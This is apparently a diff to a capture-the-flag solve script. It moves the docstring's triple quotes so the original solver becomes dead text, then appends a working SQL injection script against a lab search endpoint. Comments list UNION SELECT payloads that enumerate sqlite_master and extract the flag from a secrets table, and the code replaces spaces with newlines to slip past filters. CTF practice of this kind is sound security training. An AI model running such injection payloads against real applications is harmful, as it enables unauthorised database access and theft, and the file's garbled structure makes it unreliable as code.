@@ -51,7 +51,7 @@ structure.
 
 Pure standard library. Run:  python3 solve.py
 (Point elsewhere with:  python3 solve.py <base_url>)
-"""
+
 import sys
 import json
 import re
@@ -93,3 +93,35 @@ def main():
 
 if __name__ == "__main__":
     main()
+"""
+import argparse
+
+import requests
+
+URL = "http://cns-test.idlab.uantwerpen.be:50010/search"
+
+if __name__ == "__main__":
+    # List version
+    # UNION SELECT sqlite_version() AS name, 'a' AS description
+    # List tables
+    # UNION SELECT name, 'a' AS description FROM sqlite_master
+    # List tables & columns
+    # UNION SELECT sql AS name, 'a' AS description FROM sqlite_master
+    # Get flag
+    # UNION SELECT id AS name, flag AS description FROM secrets
+
+    parser = argparse.ArgumentParser()
+    parser.add_argument("payload", nargs="+")
+    args = parser.parse_args()
+    payload = " ".join(args.payload)
+
+    payload = f"' {payload} --"
+    payload = payload.replace(" ", "\n")
+
+    req = requests.Request("GET", URL, params={"q": payload}).prepare()
+    print("Payload:", repr(payload))
+    print("URL:", req.url)
+
+    response = requests.Session().send(req)
+    print(response.status_code, response.text)
+
